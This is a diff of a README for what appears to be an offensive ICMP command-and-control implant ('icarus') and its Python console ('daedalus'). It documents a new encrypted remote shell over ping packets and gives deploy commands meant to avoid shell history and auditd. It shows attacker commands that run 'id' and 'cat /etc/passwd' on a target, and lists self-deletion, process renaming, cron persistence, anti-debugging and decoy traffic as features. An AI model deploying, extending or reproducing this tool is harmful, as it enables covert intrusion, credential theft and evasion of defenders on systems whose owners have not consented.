@@ -9,8 +9,7 @@
 
 ICMP-based command & control implant. All communications are encrypted (AES-256-GCM, PBKDF2 600k iterations) and hidden inside ICMP Echo Request/Reply packets. No TCP, no UDP, no DNS — just ICMP.
 
-**Phase 1** (current): listener + sleep/wake + stealth + anti-analysis.
-**Phase 2** (next): bidirectional shell over ICMP (popen → encrypted reply).
+Bidirectional shell: execute commands remotely, receive output back through encrypted ICMP Reply packets. 1:1 request/reply ratio, 56-byte standard ping payloads.
 
 ---
 
@@ -18,11 +17,11 @@ ICMP-based command & control implant. All communications are encrypted (AES-256-
 
 ```
 implant/
-  icarus.c          Single-file C implant (~900 lines)
+  icarus.c          Single-file C implant (~1050 lines)
   Makefile           gcc build, strip, debug target
 
 console/
-  daedalus.py        Python ICMP trigger (sends encrypted commands)
+  daedalus.py        Python ICMP C2 console (send commands, receive output)
 ```
 
 ---
@@ -33,13 +32,13 @@ console/
 
 ```bash
 cd implant
-make            # builds + strips -> 23K binary
+make            # builds + strips -> 26K binary
 make debug      # builds with -g, no strip
 ```
 
 Requires: `gcc`, `libssl-dev` (OpenSSL).
 
-### Trigger (attacker machine)
+### Console (attacker machine)
 
 ```bash
 pip install cryptography
@@ -52,24 +51,49 @@ pip install cryptography
 ### Deploy implant
 
 ```bash
-# Production: daemonizes, self-deletes, renames process, persists via cron
+# Production: pipe key (no trace in shell history, ps, or auditd)
+echo -n "mykey" | sudo ./icarus
+
+# Production: interactive (prompts for key, no echo on screen)
 sudo ./icarus
 
-# Debug: stays in foreground, prints to stderr
-sudo ./icarus -d
+# Debug: foreground, prints to stderr
+sudo ./icarus -d -k mykey
 ```
 
-### Send commands (from attacker)
+The key is never hardcoded — you choose it at launch. The implant daemonizes, self-deletes, renames its process, and persists via cron.
+
+### Remote shell (from attacker)
 
 ```bash
-# Put implant to sleep
-sudo python3 console/daedalus.py 192.168.1.10 sleep -k <PSK>
+# Execute a command and get output back
+sudo python3 console/daedalus.py 192.168.1.10 -k mykey exec id
+sudo python3 console/daedalus.py 192.168.1.10 -k mykey exec "cat /etc/passwd"
+sudo python3 console/daedalus.py 192.168.1.10 -k mykey exec "ls -la /tmp"
 
-# Wake it up
-sudo python3 console/daedalus.py 192.168.1.10 wake -k <PSK>
+# Sleep / wake
+sudo python3 console/daedalus.py 192.168.1.10 -k mykey sleep
+sudo python3 console/daedalus.py 192.168.1.10 -k mykey wake
 ```
 
-The `-k` flag is required — no hardcoded default.
+Same key on both sides (`-k`). Wrong key = packet silently ignored.
+
+---
+
+## Protocol
+
+All packets are 56-byte ICMP payloads (standard Linux ping size). Each contains a 12-byte encrypted frame: `[verb 1B][length 1B][data 10B]`, padded with random bytes before AES-256-GCM encryption.
+
+| Flow | Description |
+|------|-------------|
+| Daedalus -> `E` chunks | Command data sent in 10-byte chunks |
+| Daedalus -> `R` | Execute the assembled command |
+| Daedalus -> `P` poll | Request next output chunk |
+| Icarus <- `0x81` data | Output chunk (more follows) |
+| Icarus <- `0x82` eof | Last output chunk |
+| Icarus <- `0x83` idle | No data available |
+
+Throughput: ~10 bytes/s at 1 request/second. Ghost-level stealth profile.
 
 ---
 
@@ -88,6 +112,8 @@ The `-k` flag is required — no hardcoded default.
 - Persistence: copies to hidden path + cron @reboot
 - Decoy ICMP pings to public DNS (8.8.8.8, 1.1.1.1, 9.9.9.9)
 - All sensitive strings XOR-encoded (invisible to `strings`)
+- Kernel ICMP reply suppression (manual reply for all pings)
+- 1:1 ICMP request/reply ratio (firewall/NAT transparent)
 
 ### Anti-Analysis
 - TracerPid debugger detection
@@ -102,18 +128,18 @@ The `-k` flag is required — no hardcoded default.
 - Offensive dummy functions behind opaque predicates (never execute)
 - Fake PAM hijack, kernel memory read, netfilter hook, eBPF loader, SELinux patch
 - Fake sysmond monitoring daemon cover story
-- All decoy strings XOR-encoded — `strings` sees nothing, disassembly sees realistic syscalls
+- All decoy strings XOR-encoded
 
 ### Resilience
 - Supervisor process (fork + waitpid + restart)
-- Exponential backoff on failure (5s → 300s max)
+- Exponential backoff on failure (5s -> 300s max)
 - Sleep/wake command support (dormant mode)
 
 ---
 
 ## Platforms
 
-- **Linux**: full feature set (daemonize, persist, anti-analysis, decoy pings)
+- **Linux**: full feature set (daemonize, persist, anti-analysis, decoy pings, bidirectional shell)
 - **Windows**: basic support (hide console, ICMP listener, crypto)
 - Portable IP/ICMP header structs (no BSD netinet dependency)
 
@@ -124,8 +150,8 @@ The `-k` flag is required — no hardcoded default.
 | Phase | Description | Status |
 |-------|-------------|--------|
 | 1 | Clean rewrite, stealth, anti-analysis, decoy | Done |
-| 2 | Bidirectional ICMP shell (popen + chunked reply) | Next |
-| 3 | ICMP steganography (DPI evasion, OS fingerprint mimicry) | Planned |
+| 2 | Bidirectional ICMP shell (chunked encrypted replies) | Done |
+| 3 | ICMP steganography (DPI evasion, OS fingerprint mimicry) | Next |
 | 4 | Daedalus TUI console + file transfer | Planned |
 | 5 | Mesh, SOCKS proxy, ECDH key exchange, in-memory exec | Planned |
 
